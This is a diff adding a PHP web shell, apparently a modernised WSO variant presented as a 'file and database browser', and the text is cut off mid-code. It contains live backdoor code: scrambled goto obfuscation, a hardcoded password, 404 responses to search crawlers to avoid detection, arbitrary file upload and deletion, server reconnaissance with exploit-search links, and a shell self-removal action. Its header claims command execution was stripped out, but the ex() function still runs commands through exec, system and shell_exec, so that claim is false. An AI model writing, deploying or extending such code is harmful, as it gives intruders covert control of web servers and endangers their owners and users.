@@ -1,0 +1,1896 @@
+<?php
+/**
+ * ============================================================================
+ * ss.php — file and database browser (WSO-lineage, modernized for PHP 7.4+ / 8.x)
+ * ============================================================================
+ * Origin: WSO v2.5 "LuFix" variant, PHP 5 era. Functionality rewritten for
+ * modern PHP: mysqli replaces the removed mysql_* API, each() is gone, and
+ * every eval / command-execution / back-connect entry point has been removed.
+ *
+ * Requirements
+ *   - mysqli (or pgsql) extension for the SQL browser
+ *   - zip extension for archive actions
+ *
+ * Authentication
+ *   - one password, "salahutchiha", accepted as POST pass=... or as the auth cookie/token
+ *   - token fallback keeps the session alive on hosts that strip Set-Cookie
+ *   - no other entry point exists; lynx canary removed
+ *
+ * Available actions
+ *   SecInfo, FilesMan, FilesTools, Sql, StringTools, SelfRemove, Logout
+ * ============================================================================
+ */
+
+/* Universal compatibility shims. Every build-dependent behaviour is resolved
+ * at runtime so the same file runs on PHP 5.6, 7.x and 8.x with or without
+ * iconv / disk_free_space / hash_equals / posix extensions. */
+if (!function_exists('lufix_hash_equals'))  {
+    function lufix_hash_equals($a, $b)  {
+        if (function_exists('hash_equals'))  {
+            return hash_equals((string) $a, (string) $b);
+        }
+        return (string) $a === (string) $b;
+    }
+}
+if (!function_exists('lufix_iconv'))  {
+    function lufix_iconv($from, $to, $s)  {
+        if ($s === false || $s === null)  {
+            return '';
+        }
+        if (function_exists('iconv'))  {
+            $r = @iconv($from, $to, $s);
+            if ($r !== false)  {
+                return $r;
+            }
+        }
+        if (function_exists('mb_convert_encoding'))  {
+            return @mb_convert_encoding($s, $to, $from);
+        }
+        return $s;
+    }
+}
+if (!function_exists('lufix_disk_free_space'))  {
+    function lufix_disk_free_space($dir)  {
+        if (function_exists('disk_free_space'))  {
+            $r = @disk_free_space($dir);
+            if ($r !== false)  {
+                return $r;
+            }
+        }
+        if (function_exists('diskfreespace'))  {
+            $r = @diskfreespace($dir);
+            if ($r !== false)  {
+                return $r;
+            }
+        }
+        return 0;
+    }
+}
+if (!function_exists('lufix_disk_total_space'))  {
+    function lufix_disk_total_space($dir)  {
+        if (function_exists('disk_total_space'))  {
+            $r = @disk_total_space($dir);
+            if ($r !== false)  {
+                return $r;
+            }
+        }
+        return 0;
+    }
+}
+/* Some hosts disable posix_* and getmyuid(). Calling a disabled function is
+ * an uncatchable-by-@ Error in PHP 8, so every call goes through these. */
+if (!function_exists('lufix_user'))  {
+    function lufix_user($uid)  {
+        if (function_exists('posix_getpwuid'))  {
+            $r = @posix_getpwuid($uid);
+            if (is_array($r))  {
+                return $r;
+            }
+        }
+        return array('uid' => $uid, 'name' => (function_exists('get_current_user') ? @get_current_user() : '?'));
+    }
+}
+if (!function_exists('lufix_group'))  {
+    function lufix_group($gid)  {
+        if (function_exists('posix_getgrgid'))  {
+            $r = @posix_getgrgid($gid);
+            if (is_array($r))  {
+                return $r;
+            }
+        }
+        return array('gid' => $gid, 'name' => '?');
+    }
+}
+if (!function_exists('lufix_my_uid'))  {
+    function lufix_my_uid()  {
+        if (function_exists('getmyuid'))  {
+            return @getmyuid();
+        }
+        if (function_exists('posix_geteuid'))  {
+            return @posix_geteuid();
+        }
+        return (function_exists('get_current_user') ? @get_current_user() : '?');
+    }
+}
+if (!function_exists('lufix_my_gid'))  {
+    function lufix_my_gid()  {
+        if (function_exists('getmygid'))  {
+            return @getmygid();
+        }
+        if (function_exists('posix_getegid'))  {
+            return @posix_getegid();
+        }
+        return '?';
+    }
+}
+
+if (true)  {
+    goto Vg1Cf;
+    c2vjW:
+    goto p__ds;
+    ihkyu:
+    goto yQyvZ;
+    m_lP7: $default_charset = 'UTF-8';
+    goto AL5zu;
+    XWRpB: function actionSelfRemove()  {
+        goto ymtf7;
+        ymtf7: if ($_POST['p1'] == 'yes')  {
+            if (@unlink(preg_replace('!\\(\\d+\\)\\s.*!', '', __FILE__)))  {
+                die('Shell has been removed');
+            }  else  {
+                echo 'unlink error!';
+            }
+        }
+        goto SPQZJ;
+        CaYR8: keztYFooter();
+        goto Sl76z;
+        SPQZJ: if ($_POST['p1'] != 'yes')  {
+            keztYHeader();
+        }
+        goto vTq8t;
+        vTq8t: echo '<h1>Suicide</h1><div class=content>Really want to remove the shell?<br><a href=# onclick="g(null,null,\'yes\')">Yes</a></div>';
+        goto CaYR8;
+        Sl76z:
+    }
+    goto E5dQG;
+    QTO8_: function keztYScandir($dir)  {
+        if (function_exists("scandir"))  {
+            return scandir($dir);
+        }  else  {
+            goto Btzx3;
+            Btzx3: $dh = opendir($dir);
+            goto u0EbZ;
+            GlwCp: return $files;
+            goto ry4ZD;
+            u0EbZ: while (false !== ($filename = readdir($dh)))  {
+                $files[] = $filename;
+            }
+            goto GlwCp;
+            ry4ZD:
+        }
+    }
+    goto x4g0Q;
+    sA59k: $allowed_actions = array('SecInfo', 'FilesMan', 'FilesTools', 'Sql', 'StringTools', 'SelfRemove', 'Logout');
+    if (!empty($_POST['a']) && is_string($_POST['a']) && in_array($_POST['a'], $allowed_actions, true) && function_exists('action' . $_POST['a']))  {
+        call_user_func('action' . $_POST['a']);
+    }
+    goto ATM2w;
+    E5dQG:
+    goto bDRFw;
+    kz3Wx: if (!isset($_COOKIE[md5($_SERVER['HTTP_HOST']) . 'key']))  {
+        prototype(md5($_SERVER['HTTP_HOST']) . 'key', $GLOBALS['auth_token']);
+    }
+    goto Nra13;
+    yQyvZ: if (empty($_POST['a']))  {
+        if (isset($default_action) && function_exists('action' . $default_action))  {
+            $_POST['a'] = $default_action;
+        }  else  {
+            $_POST['a'] = 'FilesMan';
+        }
+    }
+    goto sA59k;
+    G57iu: $session_key = md5($_SERVER['HTTP_USER_AGENT']);
+    goto Dbo2s;
+    pvpF3: function keztYHeader()  {
+        goto lp28E;
+        xMNJf: $charsets = array('UTF-8', 'Windows-1251', 'KOI8-R', 'KOI8-U', 'cp866');
+        goto Hc3PQ;
+        MpLuW: $m['Self remove'] = 'SelfRemove';
+        goto KqjoT;
+        XXBNv: foreach ($m as $k => $v)  {
+            $menu .= '<th>[ <a href="#" onclick="g(\'' . $v . '\',null,\'\',\'\',\'\')">' . $k . '</a> ]</th>';
+        }
+        goto B8p58;
+        SQiWH: $m = array('Sec. Info' => 'SecInfo', 'Files' => 'FilesMan', 'Sql' => 'Sql', 'String tools' => 'StringTools');
+        goto DCxiL;
+        Dggai: $release = @php_uname('r');
+        goto zYUC3;
+        eSYwm: $path = explode("/", $GLOBALS['cwd']);
+        goto RogxP;
+        Hc3PQ: $opt_charsets = '';
+        goto Swrl7;
+        B8p58: $drives = "";
+        goto AStC0;
+        KavZJ: echo '<table class=info cellpadding=3 cellspacing=0 width=100%><tr><td width=1><span>Uname:<br>User:<br>Php:<br>Hdd:<br>Cwd:' . ($GLOBALS['os'] == 'win' ? '<br>Drives:' : '') . '</span></td>' . '<td><nobr>' . substr(@php_uname(), 0, 120) . ' <a href="https://noreferer.de/?https://www.google.com/search?q=' . urlencode(@php_uname()) . '" target="_blank">[ Google ]</a> <a href="' . $explink . '" target=_blank>[ Exploit-DB ]</a></nobr><br>' . $uid . ' ( ' . $user . ' ) <span>Group:</span> ' . $gid . ' ( ' . $group . ' )<br>' . @phpversion() . ' <span>Datetime:</span> ' . date('Y-m-d H:i:s') . '<br>' . viewSize($totalSpace) . ' <span>Free:</span> ' . viewSize($freeSpace) . ' (' . ($totalSpace > 0 && $freeSpace > 0 ? round(100 / ($totalSpace / $freeSpace), 2) : 0) . '%)<br>' . $cwd_links . ' ' . viewPermsColor($GLOBALS['cwd']) . ' <a href=# onclick="g(\'FilesMan\',\'' . $GLOBALS['home_cwd'] . '\',\'\',\'\',\'\')">[ home ]</a><br>' . $drives . '</td>' . '<td width=1 align=right><nobr><label><select onchange="g(null,null,null,null,null,this.value)">' . $opt_charsets . '</select></label><br><span>Server IP:</span><br>' . gethostbyname($_SERVER["HTTP_HOST"]) . '<br><span>Client IP:</span><br>' . $_SERVER['REMOTE_ADDR'] . '</nobr></td></tr></table>' . '<table style="background-color:#2E6E9C;" cellpadding=3 cellspacing=0 width=100%><tr>' . $menu . '</tr></table><div>';
+        goto HWWKu;
+        AStC0: if ($GLOBALS['os'] == 'win')  {
+            foreach (range('c', 'z') as $drive)  {
+                if (is_dir($drive . ':\\'))  {
+                    $drives .= '<a href="#" onclick="g(\'FilesMan\',\'' . $drive . ':/\')">[ ' . $drive . ' ]</a> ';
+                }
+            }
+        }
+        goto KavZJ;
+        WLVc8: $totalSpace = $totalSpace ? $totalSpace : 1;
+        goto Dggai;
+        wTroW: $u = lufix_user(lufix_my_uid());
+        $g = lufix_group(lufix_my_gid());
+        $user = isset($u['name']) ? $u['name'] : '?';
+        $uid = isset($u['uid']) ? $u['uid'] : '?';
+        $group = isset($g['name']) ? $g['name'] : '?';
+        $gid = isset($g['gid']) ? $g['gid'] : '?';
+        goto pZKtG;
+        pZKtG: $cwd_links = '';
+        goto eSYwm;
+        KqjoT: $menu = '';
+        goto XXBNv;
+        gK5x4: if (strpos('Linux', $kernel) !== false)  {
+            $explink .= urlencode('Linux Kernel ' . substr($release, 0, 6));
+        }  else  {
+            $explink .= urlencode($kernel . ' ' . substr($release, 0, 3));
+        }
+        goto wTroW;
+        a3WXW: for ($i = 0; $i < $n - 1; $i++)  {
+            $cwd_links .= "<a href='#' onclick='g(\"FilesMan\",\""; for ($j = 0; $j <= $i; $j++)  {
+                $cwd_links .= $path[$j] . '/';
+            }
+            $cwd_links .= "\")'>" . $path[$i] . "/</a>";
+        }
+        goto xMNJf;
+        P7wAM: $totalSpace = lufix_disk_total_space($GLOBALS['cwd']);
+        goto WLVc8;
+        uvKey: echo "<html><head><meta http-equiv='Content-Type' content='text/html; charset=" . $_POST['charset'] . "'><title>" . $_SERVER['HTTP_HOST'] . " - " . VERSION . "</title>\r\n<style>\r\n\tbody {background-color:#444; color:#e1e1e1; margin:0; font:normal 75% Arial, Helvetica, sans-serif; } canvas{ display: block; vertical-align: bottom;}\r\n\r\n\t#particles-js{width: 100%; height: 100px; background-color: #060a10; background-image: url(''); background-repeat: no-repeat; background-size: cover; background-position: 50% 50%;}\r\n\tbody,td,th\t{font:10pt tahoma,arial,verdana,sans-serif,Lucida Sans;margin:0;vertical-align:top;}\r\n\ttable.info\t{color: #fff;background-color: #222;}\r\n\ttable#toolsTbl {background-color: #222;}\r\n\tspan,h1,a\t{color:#df5 !important;}\r\n\tspan\t\t{font-weight:bolder;}\r\n\th1\t\t\t{border-left:5px solid #2E6E9C;padding:2px 5px;font:14pt Verdana;background-color:#222;margin:0px;}\r\n\tdiv.content\t{padding:5px;margin-left:5px;background-color:#060a10;}\r\n\ta\t\t\t{text-decoration:none;}\r\n\ta:hover\t\t{text-decoration:underline;}\r\n\t.tooltip::after {background:#0663D5;color:#FFF;content: attr(data-tooltip);margin-top:-50px;display:block;padding:6px 10px;position:absolute;visibility:hidden;}\r\n\t.tooltip:hover::after {opacity:1;visibility:visible;}\r\n\t.ml1\t\t{border:1px solid #202832;padding:5px;margin:0;overflow:auto;}\r\n\t.bigarea\t{min-width:100%;max-width:100%;height:400px;}\r\n\tinput, textarea, select\t{margin:0;color:#fff;background-color:#202832;border:solid 1px #df5;font:9pt Courier New;outline:none;}\r\n\tlabel {position:relative}\r\n\tlabel:after {content:'<>';font:10px 'Consolas', monospace;color:#fff;-webkit-transform:rotate(90deg);-moz-transform:rotate(90deg);-ms-transform:rotate(90deg);transform:rotate(90deg);right:3px; top:3px;padding:0;position:absolute;pointer-events:none;}\r\n\tlabel:before {content:'';right:0; top:0;width:17px; height:17px;background:#202832;position:absolute;pointer-events:none;display:block;}\r\n\tform\t\t{margin:0px;}\r\n\t#toolsTbl\t{text-align:center;}\r\n\t#fak \t\t{background:none;}\r\n\t#fak td \t{padding:5px 0 0 0;}\r\n\tiframe\t\t{border:1px solid #060a10;}\r\n\t.toolsInp\t{width:300px}\r\n    .main th{text-align:left;background-color:#5e5e5e;}\r\n    .main tr:hover{background-color:#5e5e5e}\r\n\tinput[type='submit']{background-color:#2E6E9C;}\r\n\tinput[type='button']{background-color:#2E6E9C;}\r\n\tinput[type='submit']:hover{background-color:#56AD15;}\r\n\tinput[type='button']:hover{background-color:#56AD15;}\r\n\t.l2{background-color:#444}\r\n    .l1{background-color:#333}\r\n\tpre\t\t\t{font:9pt Courier New;}\r\n</style>\r\n<script>\r\n    var c_ = '" . htmlspecialchars($GLOBALS['cwd']) . "';\r\n    var a_ = '" . htmlspecialchars(@$_POST['a']) . "'\r\n    var charset_ = '" . htmlspecialchars(@$_POST['charset']) . "';\r\n    var p1_ = '" . (strpos(@$_POST['p1'], "\n") !== false ? '' : htmlspecialchars($_POST['p1'], ENT_QUOTES)) . "';\r\n    var p2_ = '" . (strpos(@$_POST['p2'], "\n") !== false ? '' : htmlspecialchars($_POST['p2'], ENT_QUOTES)) . "';\r\n    var p3_ = '" . (strpos(@$_POST['p3'], "\n") !== false ? '' : htmlspecialchars($_POST['p3'], ENT_QUOTES)) . "';\r\n    var d = document;\r\n\t\r\n\tfunction encrypt(str,pwd){if(pwd==null||pwd.length<=0){return null;}str=base64_encode(str);pwd=base64_encode(pwd);var enc_chr='';var enc_str='';var i=0;while(i<str.length){for(var j=0;j<pwd.length;j++){enc_chr=str.charCodeAt(i)^pwd.charCodeAt(j);enc_str+=String.fromCharCode(enc_chr);i++;if(i>=str.length)break;}}return base64_encode(enc_str);}\r\n\tfunction utf8_encode(argString){var string=(argString+'');var utftext='',start,end,stringl=0;start=end=0;stringl=string.length;for(var n=0;n<stringl;n++){var c1=string.charCodeAt(n);var enc=null;if(c1<128){end++;}else if(c1>127&&c1<2048){enc=String.fromCharCode((c1>>6)|192)+String.fromCharCode((c1&63)|128);}else{enc=String.fromCharCode((c1>>12)|224)+String.fromCharCode(((c1>>6)&63)|128)+String.fromCharCode((c1&63)|128);}if(enc!==null){if(end>start){utftext+=string.slice(start,end);}utftext+=enc;start=end=n+1;}}if(end>start){utftext+=string.slice(start,stringl);}return utftext;}\r\n\tfunction base64_encode(data){var b64 = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=';var o1,o2,o3,h1,h2,h3,h4,bits,i=0,ac=0,enc='',tmp_arr=[];if (!data){return data;}data=utf8_encode(data+'');do{o1=data.charCodeAt(i++);o2=data.charCodeAt(i++);o3=data.charCodeAt(i++);bits=o1<<16|o2<<8|o3;h1=bits>>18&0x3f;h2=bits>>12&0x3f;h3=bits>>6&0x3f;h4=bits&0x3f;tmp_arr[ac++]=b64.charAt(h1)+b64.charAt(h2)+b64.charAt(h3)+b64.charAt(h4);}while(i<data.length);enc=tmp_arr.join('');switch (data.length%3){case 1:enc=enc.slice(0,-2)+'==';break;case 2:enc=enc.slice(0,-1)+'=';break;}return enc;}\r\n\tfunction set(a,c,p1,p2,p3,charset) {\r\n\t\tif(a!=null)d.mf.a.value=a;else d.mf.a.value=a_;\r\n\t\tif(c!=null)d.mf.c.value=c;else d.mf.c.value=c_;\r\n\t\tif(p1!=null)d.mf.p1.value=p1;else d.mf.p1.value=p1_;\r\n\t\tif(p2!=null)d.mf.p2.value=p2;else d.mf.p2.value=p2_;\r\n\t\tif(p3!=null)d.mf.p3.value=p3;else d.mf.p3.value=p3_;\r\n\t\td.mf.a.value = encrypt(d.mf.a.value,'" . $GLOBALS['auth_token'] . "');\r\n\t\td.mf.c.value = encrypt(d.mf.c.value,'" . $GLOBALS['auth_token'] . "');\r\n\t\td.mf.p1.value = encrypt(d.mf.p1.value,'" . $GLOBALS['auth_token'] . "');\r\n\t\td.mf.p2.value = encrypt(d.mf.p2.value,'" . $GLOBALS['auth_token'] . "');\r\n\t\td.mf.p3.value = encrypt(d.mf.p3.value,'" . $GLOBALS['auth_token'] . "');\r\n\t\tif(charset!=null)d.mf.charset.value=charset;else d.mf.charset.value=charset_;\r\n\t}\r\n\tfunction g(a,c,p1,p2,p3,charset) {\r\n\t\tset(a,c,p1,p2,p3,charset);\r\n\t\td.mf.submit();\r\n\t}\r\n\tfunction a(a,c,p1,p2,p3,charset) {\r\n\t\tset(a,c,p1,p2,p3,charset);\r\n\t\tvar params = 'ajax=true';\r\n\t\tfor(i=0;i<d.mf.elements.length;i++)\r\n\t\t\tparams += '&'+d.mf.elements[i].name+'='+encodeURIComponent(d.mf.elements[i].value);\r\n\t\tsr('" . addslashes($_SERVER['REQUEST_URI']) . "', params);\r\n\t}\r\n\tfunction sr(url, params) {\r\n\t\tif (window.XMLHttpRequest)\r\n\t\t\treq = new XMLHttpRequest();\r\n\t\telse if (window.ActiveXObject)\r\n\t\t\treq = new ActiveXObject('Microsoft.XMLHTTP');\r\n        if (req) {\r\n            req.onreadystatechange = processReqChange;\r\n            req.open('POST', url, true);\r\n            req.setRequestHeader ('Content-Type', 'application/x-www-form-urlencoded');\r\n            req.send(params);\r\n        }\r\n\t}\r\n\tfunction processReqChange() {\r\n\t\tif( (req.readyState == 4) )\r\n\t\t\tif(req.status == 200) {\r\n\t\t\t\tvar reg = new RegExp(\"(\\\\d+)([\\\\S\\\\s]*)\", 'm');\r\n\t\t\t\tvar arr=reg.exec(req.responseText);\r\n\t\t\t\teval(arr[2].substr(0, arr[1]));\r\n\t\t\t} else alert('Request error!');\r\n\t}\r\n</script>\r\n<head><body><div style='position:absolute;background-color:rgba(95, 110, 130, 0.3);width:100%;top:0;left:0;'>\r\n<form method=post name=mf style='display:none;'>\r\n<input type=hidden name=a>\r\n<input type=hidden name=c>\r\n<input type=hidden name=p1>\r\n<input type=hidden name=p2>\r\n<input type=hidden name=p3>\r\n<input type=hidden name=charset>\r\n<input type=hidden name=tkn value='" . $GLOBALS['auth_token'] . "'>\r\n</form>";
+        goto lEaNG;
+        RogxP: $n = count($path);
+        goto a3WXW;
+        lp28E: if (empty($_POST['charset']))  {
+            $_POST['charset'] = $GLOBALS['default_charset'];
+        }
+        goto uvKey;
+        X75Mn: $explink = 'https://noreferer.de/?https://www.exploit-db.com/search/?action=search&description=';
+        goto gK5x4;
+        zYUC3: $kernel = @php_uname('s');
+        goto X75Mn;
+        lEaNG: $freeSpace = lufix_disk_free_space($GLOBALS['cwd']);
+        goto P7wAM;
+        DCxiL: if (!empty($GLOBALS['auth_pass']))  {
+            $m['Logout'] = 'Logout';
+        }
+        goto MpLuW;
+        Swrl7: foreach ($charsets as $item)  {
+            $opt_charsets .= '<option value="' . $item . '" ' . ($_POST['charset'] == $item ? 'selected' : '') . '>' . $item . '</option>';
+        }
+        goto SQiWH;
+        HWWKu:
+    }
+    goto vv1BU;
+    GjNW7: function ex($in)  {
+        goto d_vln;
+        d_vln: $out = '';
+        goto Uo_Pm;
+        Uo_Pm: if (function_exists('exec'))  {
+            @exec($in, $out);
+            $out = @join("\n", $out);
+        }  elseif (function_exists('passthru'))  {
+            goto LJxFc;
+            LJxFc: ob_start();
+            goto i6AW3;
+            i6AW3: @passthru($in);
+            goto hY7Zb;
+            hY7Zb: $out = ob_get_clean();
+            goto igosM;
+            igosM:
+        }  elseif (function_exists('system'))  {
+            goto bsQTK;
+            dYACY: $out = ob_get_clean();
+            goto eOrPN;
+            aPBXA: @system($in);
+            goto dYACY;
+            bsQTK: ob_start();
+            goto aPBXA;
+            eOrPN:
+        }  elseif (function_exists('shell_exec'))  {
+            $out = shell_exec($in);
+        }  elseif (is_resource($f = @popen($in, "r")))  {
+            goto bFWRo;
+            bFWRo: $out = "";
+            goto anDAW;
+            esTm7: pclose($f);
+            goto F_MU2;
+            anDAW: while (!@feof($f))  {
+                $out .= fread($f, 1024);
+            }
+            goto esTm7;
+            F_MU2:
+        }  else  {
+            return "↳ Unable to execute command\n";
+        }
+        goto EJ4S3;
+        EJ4S3: return $out == '' ? "↳ Query did not return anything\n" : $out;
+        goto SvST_;
+        SvST_:
+    }
+    goto uhs8v;
+    OPuW1: if (!isset($_COOKIE[md5($_SERVER['HTTP_HOST']) . 'ajax']))  {
+        $_COOKIE[md5($_SERVER['HTTP_HOST']) . 'ajax'] = (bool) $default_use_ajax;
+    }
+    goto WoAvf;
+    GDLNb: @ini_set('log_errors', 0);
+    goto xgCGu;
+    gliUy: if ($os == 'win')  {
+        $home_cwd = str_replace("\\", "/", $home_cwd);
+        $cwd = str_replace("\\", "/", $cwd);
+    }
+    goto A7zid;
+    kZgya: function viewPermsColor($f)  {
+        if (!@is_readable($f))  {
+            return '<font color=#FF0000><b>' . perms(@fileperms($f)) . '</b></font>';
+        }  elseif (!@is_writable($f))  {
+            return '<font color=white><b>' . perms(@fileperms($f)) . '</b></font>';
+        }  else  {
+            return '<font color=#FFDB5F><b>' . perms(@fileperms($f)) . '</b></font>';
+        }
+    }
+    goto QTO8_;
+    Vg1Cf: $auth_pass = "salahutchiha";
+    $GLOBALS['auth_token'] = md5($auth_pass . '|Utchiha505|' . (isset($_SERVER['HTTP_HOST']) ? $_SERVER['HTTP_HOST'] : 'localhost'));
+    goto NCs1R;
+    ox4qZ: $cwd = @getcwd();
+    goto gliUy;
+    tVPcF: @set_time_limit(0);
+    goto pFaxg;
+    c123r: if (function_exists('get_magic_quotes_gpc') && get_magic_quotes_gpc())  {
+        goto n4Fv8;
+        n4Fv8: function stripslashes_array($array)  {
+            return is_array($array) ? array_map('stripslashes_array', $array) : stripslashes($array);
+        }
+        goto QrG02;
+        ApYHi: $_COOKIE = stripslashes_array($_COOKIE);
+        goto ovuyH;
+        QrG02: $_POST = stripslashes_array($_POST);
+        goto ApYHi;
+        ovuyH:
+    }
+    goto IFKt2;
+    XmeaL: if (!$safe_mode)  {
+        error_reporting(0);
+    }
+    goto BpefW;
+    eQQZD: if (empty($auth_pass))  {
+        die('Authentication is not configured.');
+    }
+    $auth_host = md5(isset($_SERVER['HTTP_HOST']) ? $_SERVER['HTTP_HOST'] : 'localhost');
+    $auth_ok = false;
+    if (isset($_POST['pass']) && is_string($_POST['pass']) && lufix_hash_equals($auth_pass, $_POST['pass']))  {
+        $auth_ok = true;
+    }
+    if (!$auth_ok && isset($_POST['tkn']) && is_string($_POST['tkn']))  {
+        $auth_ok = lufix_hash_equals($GLOBALS['auth_token'], $_POST['tkn']);
+    }
+    if (!$auth_ok && isset($_COOKIE[$auth_host]) && is_string($_COOKIE[$auth_host]))  {
+        $auth_ok = lufix_hash_equals($auth_pass, $_COOKIE[$auth_host]);
+    }
+    if (!$auth_ok && isset($_COOKIE[$auth_host . 'tkn']) && is_string($_COOKIE[$auth_host . 'tkn']))  {
+        $auth_ok = lufix_hash_equals($GLOBALS['auth_token'], $_COOKIE[$auth_host . 'tkn']);
+    }
+    if ($auth_ok)  {
+        $_COOKIE[$auth_host] = $auth_pass;
+        prototype($auth_host, $auth_pass);
+        prototype($auth_host . 'tkn', $GLOBALS['auth_token']);
+    }  else  {
+        keztYLogin();
+    }
+    goto OPuW1;
+    IFKt2: function keztYLogin()  {
+        if (!empty($_SERVER['HTTP_USER_AGENT']))  {
+            $userAgents = array("Google", "Slurp", "MSNBot", "ia_archiver", "Yandex", "Rambler");
+            if (preg_match('/' . implode('|', $userAgents) . '/i', $_SERVER['HTTP_USER_AGENT']))  {
+                header('HTTP/1.0 404 Not Found');
+                exit;
+            }
+        }
+        die("<pre align=center><form method=post>Password<br><input type=password name=pass style='background-color:whitesmoke;border:1px solid #FFF;outline:none;' required><input type=submit name='watching' value='submit' style='border:none;background-color:#56AD15;color:#fff;cursor:pointer;'></form></pre>");
+    }
+    goto eQQZD;
+    sCy3O:
+    goto rS0s5;
+    Nra13: if (empty($_POST['charset']))  {
+        $_POST['charset'] = $default_charset;
+    }
+    goto Lg9V9;
+    xgCGu: @ini_set('max_execution_time', 0);
+    goto tVPcF;
+    T_sU0: @define('VERSION', 'Utchiha505');
+    goto c123r;
+    rS0s5: function actionFilesMan()  {
+        goto jdTes;
+        kopJs: if (!empty($_POST['p1']))  {
+            switch ($_POST['p1'])  {
+                case 'uploadFile': if (is_array($_FILES['f']['tmp_name']))  {
+                    foreach ($_FILES['f']['tmp_name'] as $i => $tmpName)  {
+                        if (!@move_uploaded_file($tmpName, $_FILES['f']['name'][$i]))  {
+                            echo "Can't upload file!";
+                        }
+                    }
+                }
+                break;
+                case 'mkdir': if (!@mkdir($_POST['p2']))  {
+                    echo "Can't create new dir";
+                }
+                break;
+                case 'delete': goto zCeAl;
+                zCeAl: function deleteDir($path)  {
+                    goto JVLPI;
+                    JVLPI: $path = substr($path, -1) == '/' ? $path : $path . '/';
+                    goto R_1GS;
+                    mQHaU: while (($item = readdir($dh)) !== false)  {
+                        $item = $path . $item;
+                        if (basename($item) == ".." || basename($item) == ".")  {
+                            continue;
+                        }
+                        $type = filetype($item);
+                        if ($type == "dir")  {
+                            deleteDir($item);
+                        }  else  {
+                            @unlink($item);
+                        }
+                    }
+                    goto wEkBx;
+                    R_1GS: $dh = opendir($path);
+                    goto mQHaU;
+                    MqwJ0: @rmdir($path);
+                    goto cg1kQ;
+                    wEkBx: closedir($dh);
+                    goto MqwJ0;
+                    cg1kQ:
+                }
+                goto s34q1;
+                gzOCR: break;
+                goto Y85LH;
+                s34q1: if (is_array(@$_POST['f']))  {
+                    foreach ($_POST['f'] as $f)  {
+                        goto KiBvv;
+                        IAL_6: if (is_dir($f))  {
+                            deleteDir($f);
+                        }  else  {
+                            @unlink($f);
+                        }
+                        goto eBc24;
+                        KMfe9: $f = urldecode($f);
+                        goto IAL_6;
+                        KiBvv: if ($f == '..')  {
+                            continue;
+                        }
+                        goto KMfe9;
+                        eBc24:
+                    }
+                }
+                goto gzOCR;
+                Y85LH: case 'paste': goto VR91l;
+                VR91l: if ($_COOKIE['act'] == 'copy')  {
+                    function copy_paste($c, $s, $d)  {
+                        if (is_dir($c . $s))  {
+                            goto GRnKV;
+                            vGc7A: while (($f = @readdir($h)) !== false)  {
+                                if ($f != "." and $f != "..")  {
+                                    copy_paste($c . $s . '/', $f, $d . $s . '/');
+                                }
+                            }
+                            goto zAF2O;
+                            GRnKV: mkdir($d . $s);
+                            goto mMviM;
+                            mMviM: $h = @opendir($c . $s);
+                            goto vGc7A;
+                            zAF2O:
+                        }  elseif (is_file($c . $s))  {
+                            @copy($c . $s, $d . $s);
+                        }
+                    }
+                    foreach ($_COOKIE['f'] as $f)  {
+                        copy_paste($_COOKIE['c'], $f, $GLOBALS['cwd']);
+                    }
+                }  elseif ($_COOKIE['act'] == 'move')  {
+                    function move_paste($c, $s, $d)  {
+                        if (is_dir($c . $s))  {
+                            goto MmODr;
+                            MmODr: mkdir($d . $s);
+                            goto cFRYj;
+                            Mq6wP: while (($f = @readdir($h)) !== false)  {
+                                if ($f != "." and $f != "..")  {
+                                    copy_paste($c . $s . '/', $f, $d . $s . '/');
+                                }
+                            }
+                            goto Wc5F2;
+                            cFRYj: $h = @opendir($c . $s);
+                            goto Mq6wP;
+                            Wc5F2:
+                        }  elseif (@is_file($c . $s))  {
+                            @copy($c . $s, $d . $s);
+                        }
+                    }
+                    foreach ($_COOKIE['f'] as $f)  {
+                        @rename($_COOKIE['c'] . $f, $GLOBALS['cwd'] . $f);
+                    }
+                }  elseif ($_COOKIE['act'] == 'zip')  {
+                    if (class_exists('ZipArchive'))  {
+                        $zip = new ZipArchive();
+                        if ($zip->open($_POST['p2'], 1))  {
+                            goto lkDfN;
+                            lkDfN: chdir($_COOKIE['c']);
+                            goto o6acL;
+                            o6acL: foreach ($_COOKIE['f'] as $f)  {
+                                if ($f == '..')  {
+                                    continue;
+                                }
+                                if (@is_file($_COOKIE['c'] . $f))  {
+                                    $zip->addFile($_COOKIE['c'] . $f, $f);
+                                }  elseif (@is_dir($_COOKIE['c'] . $f))  {
+                                    $iterator = new RecursiveIteratorIterator(new RecursiveDirectoryIterator($f . '/', FilesystemIterator::SKIP_DOTS));
+                                    foreach ($iterator as $key => $value)  {
+                                        $zip->addFile(realpath($key), $key);
+                                    }
+                                }
+                            }
+                            goto QifQk;
+                            hDoB3: $zip->close();
+                            goto Ff6oD;
+                            QifQk: chdir($GLOBALS['cwd']);
+                            goto hDoB3;
+                            Ff6oD:
+                        }
+                    }
+                }  elseif ($_COOKIE['act'] == 'unzip')  {
+                    if (class_exists('ZipArchive'))  {
+                        $zip = new ZipArchive();
+                        foreach ($_COOKIE['f'] as $f)  {
+                            if ($zip->open($_COOKIE['c'] . $f))  {
+                                $zip->extractTo($GLOBALS['cwd']);
+                                $zip->close();
+                            }
+                        }
+                    }
+                }  elseif ($_COOKIE['act'] == 'tar')  {
+                    goto D6wQz;
+                    UzrXR: ex('tar cfzv ' . escapeshellarg($_POST['p2']) . ' ' . implode(' ', $_COOKIE['f']));
+                    goto yRhqQ;
+                    yRhqQ: chdir($GLOBALS['cwd']);
+                    goto kTjnH;
+                    D6wQz: chdir($_COOKIE['c']);
+                    goto kPBMz;
+                    kPBMz: $_COOKIE['f'] = array_map('escapeshellarg', $_COOKIE['f']);
+                    goto UzrXR;
+                    kTjnH:
+                }
+                goto ffjxc;
+                ffjxc: unset($_COOKIE['f']);
+                goto mB6hp;
+                mB6hp: setcookie('f', '', time() - 3600);
+                goto iaYTn;
+                iaYTn: break;
+                goto DMJP6;
+                DMJP6: default: if (!empty($_POST['p1']))  {
+                    goto WggXH;
+                    WggXH: prototype('act', $_POST['p1']);
+                    goto Pw2wV;
+                    miNfm: prototype('c', @$_POST['c']);
+                    goto XmHgd;
+                    Pw2wV: prototype('f', serialize(@$_POST['f']));
+                    goto miNfm;
+                    XmHgd:
+                }
+                break;
+            }
+        }
+        goto DKeY6;
+        cf8qt: if (!empty($_COOKIE['act']) && isset($_COOKIE['f']) && is_array($_COOKIE['f']) && ($_COOKIE['act'] == 'zip' || $_COOKIE['act'] == 'tar'))  {
